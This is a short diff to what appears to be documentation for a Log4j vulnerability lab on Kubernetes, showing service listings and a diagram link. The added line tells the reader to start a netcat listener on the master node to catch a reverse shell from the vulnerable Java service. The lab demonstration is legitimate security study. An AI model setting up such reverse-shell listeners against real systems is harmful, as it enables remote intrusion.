@@ -23,6 +23,11 @@ NAME      TYPE       CLUSTER-IP     EXTERNAL-IP   PORT(S)                       
 cve-poc   NodePort   10.106.39.22   <none>        8090:32090/TCP,8095:32095/TCP   16d   io.kompose.service=cve-poc
 cve-web   NodePort   10.98.87.54    <none>        8080:32080/TCP                  16d   io.kompose.service=cve-web
 
+Showcase : Open a shell to the masternode execute : nc -lv " $masternode "9001  to wait for a shell connection from cve-web-service where the java code runs
+
+
+
+
 </nowiki></pre>
 ![Drawing](https://github.com/allwaysbeginner-com/log4j-kubernetes/blob/main/IMG_0009.PNG)
 
